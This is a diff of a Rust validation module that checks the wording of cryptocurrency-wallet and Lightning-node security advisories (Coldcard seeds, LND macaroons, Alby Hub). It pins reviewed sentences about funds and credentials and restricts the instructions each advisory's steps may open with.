+    "If you cannot tell which device or firmware generated the seed, treat the seed as affected.";
 const COLDCARD_DERIVED: &str = "A seed derived from an affected seed, such as a BIP-85 child seed or a Coldcard duress wallet, is affected too.";
-const COINKITE_MOVE: &str = "Follow Coinkite's own instructions to move to a new seed.";
-const LND_ROTATION: &str = "Rotate every LND macaroon now, before reconnecting anything, with your platform's or LND's own rotation procedure for its database backend; until then, treat any stolen macaroon as working.";
-const ALBY_TAKEOVER: &str = "If the management interface was exposed while running 1.7.0 through 1.18.5, treat the Hub as taken over: an app connection someone else added can keep spending without the unlock password, and closing port 8080 does not stop it.";
-const ALBY_REVOKE: &str =
-    "Revoke every app connection (NWC) in Alby Hub, following Alby's own instructions.";
-const ALBY_PASSWORD: &str = "If the Hub was taken over, change its unlock password after upgrading, following Alby's own instructions.";
-
-/// Coldcard's playbook in the order its steps must come, each phrase in exactly
-/// one step: what is affected first; nothing on the device changes before the
-/// old seed's backup is checked; then the firmware; funds and every seed stay
-/// put until a new seed, never derived from the old one, has a checked backup;
-/// Coinkite's own procedure moves to it; the old seed and its backup stay
-/// until the funds are confirmed; and the move is not finished while anything
-/// can still pay to the old wallet.
-const COLDCARD_ORDER: &[(&str, &str)] = &[
-    (
-        "treating a seed of unknown origin as affected",
-        "treat the seed as affected",
-    ),
-    ("saying a derived seed is affected too", COLDCARD_DERIVED),
-    (
-        "checking the old seed's backup before anything on the device changes",
-        COLDCARD_OLD_BACKUP_STOP,
-    ),
-    ("updating the firmware", "update the device's firmware"),
-    (
-        "holding funds and every seed until the new seed's backup is checked",
-        COLDCARD_NEW_SEED_STOP,
-    ),
-    ("Coinkite's own procedure for the new seed", COINKITE_MOVE),
-    (
-        "keeping the old seed and its backup until the funds are confirmed",
-        COLDCARD_KEEP_OLD_STOP,
-    ),
-    (
-        "finishing only when nothing can still pay to the old wallet",
-        COLDCARD_RECEIVING_STOP,
-    ),
-];
-/// Words for clearing a seed. A Coldcard sentence uses one only in a pinned
-/// stop.
-const CLEARING: &str = r"(?i)\b(clear|clears|clearing|cleared|wipe|wipes|wiping|wiped|erase|erases|erasing|erased|destroy|destroys|destroying|destroyed|reset|resets|resetting|delete|deletes|deleting|deleted|remove|removes|removing|removed)\b";
+const BTCPAY_STOLEN: &str =
+    "Upgrading alone does not stop a macaroon that was already stolen from working.";
+const ALBY_TAKEN_OVER: &str = "If it was reachable while running one of those versions, the Hub may have been taken over: an app connection someone else added can keep spending without the unlock password, and neither closing port 8080 nor upgrading stops it.";
+const TAPD_SETTLED: &str = "With the tapd invoice interceptor or any other HtlcModifier client in use, a cancelled payment can be marked settled, and an invoice marked settled before the upgrade may still show as settled after it.";
 
 /// The Coldcard facts whose questions ask about the device and firmware that
 /// generated the seed, and when, never the device in use now: a seed restored
@@ -527,108 +432,107 @@ const GENERATED: &str = r"(?i)\b(generated|created|made)\b";
 const WHEN: &str = r"(?i)\bwhen\b";
 const DEVICE_IN_USE: &str = r"(?i)\b(do|does|are|is) you\b|\byou (use|run|own|have|sign)\b|\b(now|today|current|currently)\b";
 
-/// CVE-2026-119757's rotation step: when to rotate (while BTCPay Server is
-/// offline or once it is fixed, never while an affected version runs, so the
-/// flaw cannot leak the new macaroons and a stolen one is not left working for
-/// the whole wait), then the pinned rotation by the platform's or LND's own
-/// procedure for its database backend. It holds on every install: BTCPay's
-/// own Docker install, Umbrel and other node platforms, and an external or
-/// bare-metal LND on any storage. No other sentence names a macaroon.
-const LND_ROTATION_TIMING: &str = "If an LND node was set up with BTCPay Server or connected to it while it ran an affected version, take this step while BTCPay Server is offline or once it reports 2.4.7 or newer, and never while an affected version is running.";
-/// The step right after it: reconnect only a fixed BTCPay Server.
-const BTCPAY_RECONNECT: &str = "Then connect BTCPay Server to LND again, once it reports 2.4.7 or newer, and reconnect any app that reaches LND another way (your own reverse proxy, Tor service or forwarded port, for example LND REST over Tor for Zeus).";
-/// Its required LND question and the one step that clears an install, both
-/// about any LND set up with or connected to BTCPay Server, not only one it
-/// takes Lightning payments with.
-const BTCPAY_LND_QUESTION: &str =
-    "Is an LND node set up with, or connected to, this BTCPay Server?";
-const BTCPAY_NO_LND: &str = "If no LND node was ever set up with this BTCPay Server or connected to it while it ran an affected version, upgrade anyway; the credential theft risk does not apply to you.";
-
-/// The words each advisory's steps open a clause with. A clause starts a step
-/// or follows `. , ; :`, a bracket, "and", "or", "but", "so" or "then"; the
-/// words in `QUALIFIERS` are skipped, so "first close" opens with "close", and
-/// so are versions and numbers. An instruction that opens a clause with a word
-/// the advisory's reviewed steps never open one with fails until this list is
-/// reviewed and changed. The list must match the feed exactly. It only sees the
-/// first word of each clause, so a new instruction that opens with a word the
+/// The words each advisory's steps open a clause with, in the feed and in its
+/// corpus record's own playbook. A clause starts a step or follows `. , ; :`,
+/// a bracket, "and", "or", "but", "so" or "then"; the words in `QUALIFIERS`
+/// are skipped, so "first close" opens with "close", and so are versions and
+/// numbers. An instruction that opens a clause with a word the advisory's
+/// reviewed steps never open one with fails until this list is reviewed and
+/// changed. The list must match the documents exactly. It only sees the first
+/// word of each clause, so a new instruction that opens with a word the
 /// advisory already uses ("Use your wallet to settle the test invoice.")
 /// passes it: that is why a sentence about funds, seeds, passphrases or
-/// credentials must be one of `PINNED`. Pinned sentences, held word for word,
-/// are not counted here.
+/// credentials must be pinned. Pinned sentences, held word for word, are not
+/// counted here.
 const STEP_OPENERS: &[(&str, &str)] = &[
     (
         "CVE-2024-3094",
-        "check for if image in install liblzma reboot restart the treat",
+        "check for if image in install liblzma note on reboot restart run the treat update",
     ),
-    ("CVE-2024-35202", "at check go if newer restart the upgrade"),
     (
-        "CVE-2024-38359",
-        "at check for if newer releases remove upgrade",
+        "CVE-2024-35202",
+        "at check go if itself newer restart the update upgrade",
+    ),
+    (
+        LND_ONION,
+        "at check for if lncli newer releases remove update upgrade versions",
     ),
     (
         "CVE-2024-49379",
-        "bookmark by check if never newer open treat until updating upgrade versions",
+        "bookmark check do if newer treat until update updating upgrade versions",
     ),
     (
         "CVE-2024-52911",
-        "at before check do exploiting has if newer releases the through unlikely upgrade",
+        "at before check do exploiting has if later newer older releases the through unlikely update upgrade",
     ),
-    ("CVE-2024-52922", "at check if newer nothing this upgrade"),
-    ("CVE-2025-46598", "at check if newer upgrade"),
+    (
+        "CVE-2024-52922",
+        "at check if it newer nothing this update upgrade",
+    ),
+    ("CVE-2025-46598", "at check if later newer update upgrade"),
     (
         "CVE-2025-62859",
-        "at check every has if newer the upgrade whether",
+        "at check every has if later newer the update upgrade whether",
     ),
     (
         "CVE-2025-62861",
-        "a at check has if lines newer on releases restart template the through upgrade",
+        "a at check has if later lines mining newer on releases restart template the through to update upgrade",
     ),
     (
         "CVE-2026-117346",
-        "a check fix if newer on plan reindex restarting upgrade upgrading versions whether which with",
+        "a check fix if keeps macos newer on plan reindex restarting the this update updating upgrade upgrading versions whether which windows with",
     ),
     (
         "CVE-2026-117349",
-        "check fix lines newer on restart until upgrade versions watch which",
+        "any check fix lines newer on restart until update upgrade versions watch which",
     ),
     (
         BTCPAY_MACAROONS,
-        "an another at check connect connected for forwarded if in including maintenance never newer on once reconnect take tor update upgrade use whether your",
+        "at btcpay check connected including is later newer update upgrade whether",
     ),
-    (RTL, "a check if keep limit older the which"),
+    (
+        RTL,
+        "a check later newer older ride rtl the update upgrade which",
+    ),
     (
         CASHU,
-        "as back check contact container for if newer upgrade",
+        "as back check contact container for if later newer pip the upgrade",
     ),
-    (ALBY_HUB, "close if limit newer on publish upgrade with"),
+    (
+        ALBY_HUB,
+        "alby check forwarded including later newer tunnel update upgrade whether",
+    ),
     (
         "x_btcpay-2026-v2.4.7-85-security-findings",
-        "another check if in maintenance newer on review update upgrade use",
+        "another check if in later maintenance newer on review server update upgrade use",
     ),
     (
         "x_cln-2026-v26.06.8-unspecified-vulnerabilities",
-        "check for if newer the treat upgrade",
+        "a because check do for if lightning-cli newer the treat update upgrade",
     ),
-    (COLDCARD, "an edge mk3 mk5 newer standard update upgrade"),
+    (
+        COLDCARD,
+        "an edge mk3 mk5 newer standard track update upgrade",
+    ),
     (
         FEDIMINT,
-        "as carries check coordinate do go if make newer older on one the upgrade",
+        "as below carries check coordinate do gatewayd go guardians if later make newer not older on one the upgrade version",
     ),
     (
         BRONTIDE,
-        "at check disconnect for if look newer the upgrade",
+        "at check disconnect for gets if lncli look newer the update upgrade",
     ),
     (
         DNS,
-        "after check fixes if newer on remove restart set upgrade versions whether",
+        "after check fixes if line newer on remove restart set update upgrade versions whether",
     ),
     (
         GOSSIP,
-        "a are at check earlier if newer not releases restart upgrade",
+        "a are at check earlier if later newer not releases restart update upgrade",
     ),
     (
         TAPD,
-        "at both check lightning lnd newer no older tapd treat upgrade with",
+        "at both check later lightning lnd newer no older tapd treat update upgrade which with",
     ),
 ];
 /// Words that only qualify the verb after them.
@@ -656,21 +560,30 @@ static SECRETS: LazyLock<Vec<(&str, Regex)>> = LazyLock::new(|| {
         .map(|(term, pattern)| (*term, Regex::new(pattern).unwrap()))
         .collect()
 });
-// Money, moving it, rotating a credential, and a seed's backup or randomness.
+// Money, moving it, rotating a credential, a seed's backup or randomness, and
+// the same pieces glued into command names.
 static FUND_TALK: LazyLock<Vec<Regex>> = LazyLock::new(|| {
-    [FUND_WORDS, FUND_VERBS, ROTATION_WORDS, SEED_WORDS]
+    [FUND_WORDS, FUND_VERBS, ROTATION_WORDS, SEED_WORDS, GLUED]
+        .iter()
+        .map(|pattern| Regex::new(pattern).unwrap())
+        .collect()
+});
+// Moving funds or rotating a credential.
+static MOVING: LazyLock<Vec<Regex>> = LazyLock::new(|| {
+    [FUND_VERBS, ROTATION_WORDS]
         .iter()
         .map(|pattern| Regex::new(pattern).unwrap())
         .collect()
 });
 static PROCEDURE_WORDS: LazyLock<Regex> = LazyLock::new(|| Regex::new(PROCEDURE).unwrap());
+static INSTRUCTIONS: LazyLock<Regex> = LazyLock::new(|| Regex::new(INSTRUCTION_VERBS).unwrap());
+static ADVICE: LazyLock<Regex> = LazyLock::new(|| Regex::new(KEPT_ADVICE).unwrap());
+static STOPS: LazyLock<Regex> = LazyLock::new(|| Regex::new(STOP_OR_TIMING).unwrap());
 static LINKS: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"https?://\S+").unwrap());
 static PAST: LazyLock<Regex> = LazyLock::new(|| Regex::new(PAST_CLAUSE).unwrap());
-static CLEARS: LazyLock<Regex> = LazyLock::new(|| Regex::new(CLEARING).unwrap());
 static GENERATED_WORDS: LazyLock<Regex> = LazyLock::new(|| Regex::new(GENERATED).unwrap());
 static WHEN_WORD: LazyLock<Regex> = LazyLock::new(|| Regex::new(WHEN).unwrap());
 static IN_USE: LazyLock<Regex> = LazyLock::new(|| Regex::new(DEVICE_IN_USE).unwrap());
-static MACAROON: LazyLock<Regex> = LazyLock::new(|| Regex::new(r"(?i)\bmacaroon").unwrap());
 
 fn advisories_dir() -> &'static Path {
     Path::new(concat!(env!("CARGO_MANIFEST_DIR"), "/../../advisories"))
@@ -1191,10 +1104,20 @@ fn text_problems(text: &str) -> Vec<&'static str> {
     problems
 }
 
+/// `text` with each name in `PROPER_NAMES` read as the plain words beside it.
+fn plain_names(text: &str) -> String {
+    let mut text = text.to_owned();
+    for (name, plain) in PROPER_NAMES {
+        text = text.replace(name, plain);
+    }
+    text
+}
+
 fn secrets_named(text: &str) -> Vec<&'static str> {
+    let text = plain_names(text);
     SECRETS
         .iter()
-        .filter(|(_, pattern)| pattern.is_match(text))
+        .filter(|(_, pattern)| pattern.is_match(&text))
         .map(|(term, _)| *term)
         .collect()
 }
@@ -1224,184 +1147,143 @@ fn sentences(text: &str) -> Vec<&str> {
 }
 
 /// Whether a sentence names funds, a seed, a passphrase or a credential, or
-/// uses a word for moving funds or rotating a credential. Links are left out
-/// (other rules hold them), and so are the names in `PROPER_NAMES`.
+/// uses a word for moving funds or rotating a credential, alone or glued into
+/// a command name. Links are left out (other rules hold them), and so are the
+/// names in `PROPER_NAMES`.
 fn sensitive(sentence: &str) -> bool {
-    let mut text = LINKS.replace_all(sentence, " a link ").into_owned();
-    for (name, plain) in PROPER_NAMES {
-        text = text.replace(name, plain);
-    }
+    let text = plain_names(&LINKS.replace_all(sentence, " a link "));
     FUND_TALK.iter().any(|pattern| pattern.is_match(&text)) || !secrets_named(&text).is_empty()
 }
 
-/// A form's slots, lowercased, in the order the form first names them.
-fn slots_of(form: &str) -> Vec<String> {
-    let mut slots: Vec<String> = Vec::new();
-    for piece in form.split('{').skip(1) {
-        let slot = piece
-            .split('}')
-            .next()
-            .unwrap_or_default()
-            .to_ascii_lowercase();
-        if !slots.contains(&slot) {
-            slots.push(slot);
-        }
-    }
-    slots
+/// Whether a sentence uses a word for moving funds or rotating a credential.
+fn moves_or_rotates(sentence: &str) -> bool {
+    let text = plain_names(sentence);
+    MOVING.iter().any(|pattern| pattern.is_match(&text))
 }
 
-/// A form with its fill-ins, one per slot in `slots_of` order. `{slot}` takes
-/// the fill-in as written and `{Slot}` with a capital first letter; each must be
-/// one of the slot's reviewed values in `fill_ins`.
-fn render(
-    form: &str,
-    values: &[&str],
-    fill_ins: &[(&str, &[&str])],
-) -> Result<String, &'static str> {
-    let slots = slots_of(form);
-    if values.len() != slots.len() {
-        return Err("needs exactly one fill-in per slot");
-    }
-    for (slot, value) in slots.iter().zip(values) {
-        let reviewed = fill_ins
-            .iter()
-            .find(|(known, _)| known == slot)
-            .is_some_and(|(_, reviewed)| reviewed.contains(value));
-        if !reviewed {
-            return Err("a fill-in that is not reviewed for its slot");
-        }
-    }
-    let mut sentence = String::new();
-    let mut pieces = form.split('{');
-    sentence.push_str(pieces.next().unwrap_or_default());
-    for piece in pieces {
-        let (name, rest) = piece.split_once('}').ok_or("a slot that is not closed")?;
-        let slot = name.to_ascii_lowercase();
-        let index = slots.iter().position(|known| *known == slot).unwrap();
-        let value = values[index];
-        if name.starts_with(|c: char| c.is_ascii_uppercase()) {
-            let mut chars = value.chars();
-            sentence.extend(chars.next().map(|first| first.to_ascii_uppercase()));
-            sentence.push_str(chars.as_str());
-        } else {
-            sentence.push_str(value);
-        }
-        sentence.push_str(rest);
-    }
-    Ok(sentence)
+/// The vendor sentence for what a money advisory involves and whose advisory
+/// to read.
+fn vendor_sentence(thing: &str, vendor: &str) -> String {
+    VENDOR_FORM
+        .replace("{thing}", thing)
+        .replace("{vendor}", vendor)
 }
 
-/// Each advisory's pinned sentences as they read, with their place in the
-/// list (counted from one). A form that cannot be rendered is left out here;
-/// `pinned_list_problems` reports it.
-fn pinned_sentences<'a>(list: &[(&'a str, Pinned)]) -> BTreeMap<&'a str, Vec<(usize, String)>> {
-    let mut pinned: BTreeMap<&str, Vec<(usize, String)>> = BTreeMap::new();
-    for (index, (id, sentence)) in list.iter().enumerate() {
-        let text = match sentence {
-            Pinned::Kept(text) => Ok((*text).to_owned()),
-            Pinned::Form(form, values) => render(form, values, FILL_INS),
-        };
-        if let Ok(text) = text {
-            pinned.entry(id).or_default().push((index + 1, text));
-        }
-    }
-    pinned
+/// Advisory `id`'s vendor sentence, when it is a money advisory.
+fn vendor_sentence_of(id: &str) -> Option<String> {
+    MONEY_CLASS
+        .iter()
+        .find(|(class_id, _, _)| *class_id == id)
+        .map(|(_, thing, vendor)| vendor_sentence(thing, vendor))
 }
 
-/// Whether `sentence` is one of advisory `id`'s pinned sentences.
-fn is_pinned(pinned: &BTreeMap<&str, Vec<(usize, String)>>, id: &str, sentence: &str) -> bool {
-    pinned
-        .get(id)
-        .is_some_and(|sentences| sentences.iter().any(|(_, text)| text == sentence))
+fn is_money(id: &str) -> bool {
+    MONEY_CLASS.iter().any(|(class_id, _, _)| *class_id == id)
 }
 
-/// What is wrong with a pinned list and its fill-ins: a form that is not one
-/// of the reviewed forms or cannot be rendered, a sentence that is not exactly
-/// one plain sentence or names nothing that needs pinning, a kept sentence that
-/// opens a clause with a verb for moving funds, handling a seed or rotating a
-/// credential, a sentence pinned twice, a vendor form that names no one's own
-/// procedure, a procedure fill-in that could spell out steps, and a reviewed
-/// fill-in no sentence uses.
-fn pinned_list_problems(list: &[(&str, Pinned)], fill_ins: &[(&str, &[&str])]) -> Vec<String> {
+/// Whether `sentence` is one of advisory `id`'s sentences in `kept`, or its
+/// vendor sentence.
+fn is_pinned(kept: &[(&str, &str)], id: &str, sentence: &str) -> bool {
+    kept.iter()
+        .any(|(kept_id, text)| *kept_id == id && *text == sentence)
+        || vendor_sentence_of(id).is_some_and(|vendor| vendor == sentence)
+}
+
+/// What is wrong with a kept list: a sentence that is not exactly one plain
+/// sentence or names nothing that needs pinning, one that opens a clause with
+/// a verb for moving funds, handling a seed or rotating a credential or tells
+/// the reader what to do ("you can", "please", "do not"), a vendor sentence
+/// (those come only from `MONEY_CLASS`), and a sentence kept twice.
+fn kept_list_problems(list: &[(&str, &str)]) -> Vec<String> {
     let mut problems = Vec::new();
     let mut seen = BTreeSet::new();
-    let mut used = BTreeSet::new();
-    for (index, (id, pinned)) in list.iter().enumerate() {
-        let place = format!("{id} pinned sentence {}", index + 1);
-        let sentence = match pinned {
-            Pinned::Kept(text) => {
-                if clause_openers(text)
-                    .iter()
-                    .any(|opener| PROCEDURE_WORDS.is_match(opener))
-                {
-                    problems.push(format!(
-                        "{place}: a kept sentence opens a clause with a verb for moving funds, handling a seed or rotating a credential"
-                    ));
-                }
-                (*text).to_owned()
-            }
-            Pinned::Form(form, values) => {
-                if *form != STOP_FORM && !VENDOR_FORMS.contains(form) {
-                    problems.push(format!("{place}: not one of the reviewed forms"));
-                    continue;
-                }
-                match render(form, values, fill_ins) {
-                    Ok(sentence) => {
-                        used.extend(slots_of(form).into_iter().zip(values.iter().copied()));
-                        sentence
-                    }
-                    Err(problem) => {
-                        problems.push(format!("{place}: {problem}"));
-                        continue;
-                    }
-                }
-            }
-        };
-        if sentences(&sentence) != [sentence.as_str()] {
+    for (index, (id, sentence)) in list.iter().enumerate() {
+        let place = format!("{id} kept sentence {}", index + 1);
+        if sentences(sentence) != [*sentence] {
             problems.push(format!("{place}: not exactly one sentence"));
         }
-        if !sensitive(&sentence) {
+        if !sensitive(sentence) {
             problems.push(format!("{place}: names nothing that needs pinning"));
         }
-        for problem in text_problems(&sentence) {
+        for problem in text_problems(sentence) {
             problems.push(format!("{place}: {problem}"));
         }
-        if !seen.insert((*id, sentence)) {
-            problems.push(format!("{place}: pinned twice"));
+        if clause_openers(sentence)
+            .iter()
+            .any(|opener| PROCEDURE_WORDS.is_match(opener))
+        {
+            problems.push(format!(
+                "{place}: opens a clause with a verb for moving funds, handling a seed or rotating a credential"
+            ));
+        }
+        if ADVICE.is_match(sentence) {
+            problems.push(format!(
+                "{place}: tells the reader what to do; a kept sentence states a fact, a check or a question"
+            ));
+        }
+        if sentence.contains("own advisory") {
+            problems.push(format!(
+                "{place}: a vendor sentence comes only from MONEY_CLASS"
+            ));
+        }
+        if !seen.insert((*id, *sentence)) {
+            problems.push(format!("{place}: kept twice"));
         }
     }
-    for form in VENDOR_FORMS {
-        if !form.contains("'s own ") {
-            problems.push("a vendor form names no one's own procedure".to_owned());
+    problems
+}
+
+/// What is wrong with the money tables: an advisory listed twice, a word for
+/// what it involves that is not in `THINGS`, a vendor sentence that is not one
+/// plain sentence, a required fact for an advisory outside the class or one
+/// with a stopping point or timing, and an instruction in `openers` beyond
+/// `MONEY_INSTRUCTIONS`.
+fn money_list_problems(
+    class: &[(&str, &str, &str)],
+    facts: &[(&str, &str)],
+    openers: &str,
+) -> Vec<String> {
+    let mut problems = Vec::new();
+    let mut seen = BTreeSet::new();
+    for (id, thing, vendor) in class {
+        if !seen.insert(*id) {
+            problems.push(format!("{id}: listed twice in MONEY_CLASS"));
+        }
+        if !THINGS.contains(thing) {
+            problems.push(format!(
+                "{id}: what it involves is not one of the reviewed words in THINGS"
+            ));
+        }
+        let sentence = vendor_sentence(thing, vendor);
+        if vendor.trim().is_empty()
+            || sentences(&sentence) != [sentence.as_str()]
+            || !text_problems(&sentence).is_empty()
+        {
+            problems.push(format!(
+                "{id}: its vendor sentence is not one plain sentence"
+            ));
         }
     }
-    for (slot, values) in fill_ins {
-        for value in *values {
-            if !used.contains(&((*slot).to_owned(), *value)) {
-                problems.push(format!(
-                    "a reviewed {slot} fill-in is not used; drop it from FILL_INS"
-                ));
-            }
-            if matches!(*slot, "done" | "condition")
-                && clause_openers(value)
-                    .iter()
-                    .any(|opener| PROCEDURE_WORDS.is_match(opener))
-            {
-                problems.push(format!(
-                    "a {slot} fill-in opens a clause with a verb for moving funds, handling a seed or rotating a credential"
-                ));
-            }
-            let words: Vec<&str> = value.split_whitespace().collect();
-            if *slot == "procedure"
-                && (value.contains([',', ';', ':'])
-                    || words.len() > 8
-                    || words.iter().any(|word| JOINERS.contains(word)))
-            {
-                problems.push(
-                    "a procedure fill-in could spell out steps: one short phrase, no list"
-                        .to_owned(),
-                );
-            }
+    for (id, fact) in facts {
+        if !class.iter().any(|(class_id, _, _)| class_id == id) {
+            problems.push(format!(
+                "{id}: a required fact for an advisory outside MONEY_CLASS"
+            ));
+        }
+        if sentences(fact) != [*fact] || STOPS.is_match(fact) {
+            problems.push(format!(
+                "{id}: a required fact is one sentence with no stopping point or timing"
+            ));
+        }
+    }
+    for word in openers.split_whitespace() {
+        let instruction = INSTRUCTIONS.is_match(word)
+            || PROCEDURE_WORDS.is_match(word)
+            || MOVING.iter().any(|pattern| pattern.is_match(word));
+        if instruction && !MONEY_INSTRUCTIONS.contains(&word) {
+            problems.push(format!(
+                "MONEY_OPENERS holds the instruction {word:?}, which a money advisory never gives"
+            ));
         }
     }
     problems
@@ -1445,65 +1327,312 @@ fn operator_texts(entry: &Value) -> Vec<(String, &str)> {
     texts
 }
 
-/// The steps of a corpus record's own playbook, each with its place.
-/// `gd-scan` shows them in its report, so an operator reads them too.
-fn corpus_texts(record: &Value) -> Vec<(String, &str)> {
+/// The steps of a corpus record's own playbook. `gd-scan` shows them in its
+/// report and alerts, so an operator reads them too.
+fn corpus_steps(record: &Value) -> Vec<&str> {
     record["database_specific"]["guard_dog"]["playbook"]
         .as_array()
-        .into_iter()
-        .flatten()
-        .filter_map(Value::as_str)
-        .enumerate()
-        .map(|(index, step)| (format!("corpus playbook step {}", index + 1), step))
-        .collect()
+        .map(|steps| steps.iter().filter_map(Value::as_str).collect())
+        .unwrap_or_default()
 }
 
-/// Every sentence an operator reads, in the feed or in a corpus record's own
-/// playbook, that names funds, a seed, a passphrase or a credential, or uses a
-/// word for moving funds or rotating a credential, and is not one of its
-/// advisory's pinned sentences; every pinned sentence neither uses any more;
-/// and every pinned advisory the feed lacks.
-fn pinned_problems(feed: &Value, corpus: &BTreeMap<String, Value>) -> Vec<String> {
-    let pinned = pinned_sentences(PINNED);
-    let mut problems = Vec::new();
-    let mut seen = BTreeSet::new();
-    let mut used = BTreeSet::new();
-    let feed_texts = feed["entries"]
-        .as_array()
-        .unwrap()
-        .iter()
-        .flat_map(|entry| {
-            let id = entry["id"].as_str().unwrap_or_default();
-            seen.insert(id);
+/// A document's entries by ID; the first of a repeated ID wins (the coverage
+/// test refuses repeats).
+fn first_by_id(document: &Value) -> BTreeMap<&str, &Value> {
+    let mut entries = BTreeMap::new();
+    for entry in document["entries"].as_array().into_iter().flatten() {
+        entries
+            .entry(entry["id"].as_str().unwrap_or_default())
+            .or_insert(entry);
+    }
+    entries
+}
+
+/// Every text an operator reads, with its advisory and place: the feed's
+/// steps, questions and notes, the index's inclusion reasons, and each corpus
+/// record's own playbook and summary, which `gd-scan` shows.
+fn all_texts<'a>(
+    feed: &'a Value,
+    index: &'a Value,
+    corpus: &'a BTreeMap<String, Value>,
+) -> Vec<(&'a str, String, &'a str)> {
+    let mut texts = Vec::new();
+    for entry in feed["entries"].as_array().into_iter().flatten() {
+        let id = entry["id"].as_str().unwrap_or_default();
+        texts.extend(
             operator_texts(entry)
                 .into_iter()
-                .map(move |(place, text)| (id, place, text))
-        })
-        .collect::<Vec<_>>();
-    let record_texts = corpus.iter().flat_map(|(id, record)| {
-        corpus_texts(record)
-            .into_iter()
-            .map(move |(place, text)| (id.as_str(), place, text))
-    });
-    for (id, place, text) in feed_texts.into_iter().chain(record_texts) {
+                .map(|(place, text)| (id, place, text)),
+        );
+    }
+    for entry in index["entries"].as_array().into_iter().flatten() {
+        if let Some(reason) = entry["inclusion_reason"].as_str() {
+            let id = entry["id"].as_str().unwrap_or_default();
+            texts.push((id, "inclusion reason".to_owned(), reason));
+        }
+    }
+    for (id, record) in corpus {
+        texts.extend(
+            corpus_steps(record)
+                .into_iter()
+                .enumerate()
+                .map(|(index, step)| {
+                    (
+                        id.as_str(),
+                        format!("corpus playbook step {}", index + 1),
+                        step,
+                    )
+                }),
+        );
+        if let Some(summary) = record["summary"].as_str() {
+            texts.push((id.as_str(), "corpus summary".to_owned(), summary));
+        }
+    }
+    texts
+}
+
+/// Every sentence an operator reads that names funds, a seed, a passphrase or
+/// a credential, or uses a word for moving funds or rotating a credential, and
+/// is not one of its advisory's pinned sentences; every kept sentence no text
+/// uses any more; and every kept advisory that no document has.
+fn pinned_problems(feed: &Value, index: &Value, corpus: &BTreeMap<String, Value>) -> Vec<String> {
+    let mut problems = Vec::new();
+    let mut used = BTreeSet::new();
+    let mut seen = BTreeSet::new();
+    for (id, place, text) in all_texts(feed, index, corpus) {
+        seen.insert(id.to_owned());
         for sentence in sentences(text) {
-            if is_pinned(&pinned, id, sentence) {
-                used.insert((id, sentence));
+            if is_pinned(KEPT, id, sentence) {
+                used.insert((id.to_owned(), sentence.to_owned()));
             } else if sensitive(sentence) {
                 problems.push(format!("{id} {place}: {NOT_PINNED}"));
             }
         }
     }
-    for (id, sentences) in &pinned {
-        for (number, sentence) in sentences {
-            if !used.contains(&(*id, sentence.as_str())) {
+    for (number, (id, sentence)) in KEPT.iter().enumerate() {
+        if !used.contains(&((*id).to_owned(), (*sentence).to_owned())) {
+            problems.push(format!(
+                "{id}: kept sentence {} is no longer used; drop it from KEPT",
+                number + 1
+            ));
+        }
+    }
+    let kept_ids: BTreeSet<&str> = KEPT.iter().map(|(id, _)| *id).collect();
+    for id in kept_ids {
+        if !seen.contains(id) {
+            problems.push(format!("{id}: in KEPT but in no document"));
+        }
+    }
+    problems
+}
+
+/// Rule (1) for every money advisory. Each playbook, in the feed and in the
+/// corpus, holds its vendor sentence exactly once, before the first upgrade,
+/// and each of its `REQUIRED_FACTS` exactly once. Outside the vendor sentence
+/// no clause opens with a word outside `MONEY_OPENERS`, so the only
+/// instructions are `MONEY_INSTRUCTIONS`, and no sentence holds a stopping
+/// point or timing. Its questions ask for facts, never actions; the vendor
+/// sentence is in no question, note, inclusion reason or summary; its
+/// inclusion reason holds no stopping point or timing; and every reviewed
+/// money opener is still used.
+fn money_class_problems(
+    feed: &Value,
+    index: &Value,
+    corpus: &BTreeMap<String, Value>,
+) -> Vec<String> {
+    let entries = first_by_id(feed);
+    let reasons = first_by_id(index);
+    let openers: BTreeSet<&str> = MONEY_OPENERS.split_whitespace().collect();
+    let mut used_openers = BTreeSet::new();
+    let mut problems = Vec::new();
+    for (id, thing, vendor) in MONEY_CLASS {
+        let vendor = vendor_sentence(thing, vendor);
+        let documents = [
+            (
+                "feed playbook",
+                "step",
+                entries.get(id).map(|entry| steps_of(entry)),
+            ),
+            (
+                "corpus playbook",
+                "corpus playbook step",
+                corpus.get(*id).map(corpus_steps),
+            ),
+        ];
+        for (document, label, steps) in documents {
+            let Some(steps) = steps else {
+                problems.push(format!("{id}: no {document}"));
+                continue;
+            };
+            let mut vendor_at = Vec::new();
+            let mut upgrade_at = None;
+            let mut facts: BTreeMap<&str, usize> = BTreeMap::new();
+            for (index, step) in steps.iter().enumerate() {
+                let place = format!("{id} {label} {}", index + 1);
+                for (number, sentence) in sentences(step).into_iter().enumerate() {
+                    if sentence == vendor {
+                        vendor_at.push((index, number));
+                        continue;
+                    }
+                    if REQUIRED_FACTS
+                        .iter()
+                        .any(|(fact_id, fact)| fact_id == id && *fact == sentence)
+                    {
+                        *facts.entry(sentence).or_default() += 1;
+                    }
+                    if STOPS.is_match(sentence) {
+                        problems.push(format!("{place}: {STOP_OR_TIMING_LABEL}"));
+                    }
+                    let clause = clause_openers(sentence);
+                    if clause
+                        .iter()
+                        .any(|opener| !openers.contains(opener.as_str()))
+                    {
+                        problems.push(format!("{place}: {MONEY_OPENER_LABEL}"));
+                    }
+                    if upgrade_at.is_none()
+                        && clause
+                            .iter()
+                            .any(|opener| opener == "upgrade" || opener == "update")
+                    {
+                        upgrade_at = Some((index, number));
+                    }
+                    used_openers.extend(clause);
+                }
+            }
+            match (vendor_at.as_slice(), upgrade_at) {
+                ([at], Some(upgrade)) if *at < upgrade => {}
+                ([_], Some(_)) => problems.push(format!(
+                    "{id} {document}: the vendor sentence must come before the upgrade"
+                )),
+                ([_], None) => problems.push(format!("{id} {document}: no step names the upgrade")),
+                _ => problems.push(format!(
+                    "{id} {document}: needs its vendor sentence exactly once"
+                )),
+            }
+            for (fact_id, fact) in REQUIRED_FACTS {
+                if fact_id == id && facts.get(fact) != Some(&1) {
+                    problems.push(format!(
+                        "{id} {document}: must state each of its REQUIRED_FACTS once"
+                    ));
+                }
+            }
+        }
+        let mut elsewhere = Vec::new();
+        if let Some(entry) = entries.get(id) {
+            elsewhere.extend(
+                operator_texts(entry)
+                    .into_iter()
+                    .filter(|(place, _)| !place.starts_with("step ")),
+            );
+            for (index, question) in entry["questions"]
+                .as_array()
+                .into_iter()
+                .flatten()
+                .enumerate()
+            {
+                let text = question["question"].as_str().unwrap_or_default();
+                let first = text.split_whitespace().next().unwrap_or_default();
+                if !QUESTION_WORDS.contains(&first)
+                    || STOPS.is_match(text)
